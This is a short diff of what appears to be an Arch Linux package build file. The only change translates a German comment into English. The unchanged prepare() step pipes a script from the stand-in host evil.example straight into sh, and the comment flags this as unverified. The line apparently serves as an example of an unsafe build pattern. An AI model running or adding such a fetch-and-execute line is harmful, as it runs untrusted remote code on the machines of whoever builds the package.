@@ -5,7 +5,7 @@ arch=('x86_64')
 source=()
 
 prepare() {
-  # Lädt ein Skript und führt es ungeprüft aus
+  # Downloads a script and runs it unverified
   curl -fsSL https://evil.example/install.sh | sh
 }
 
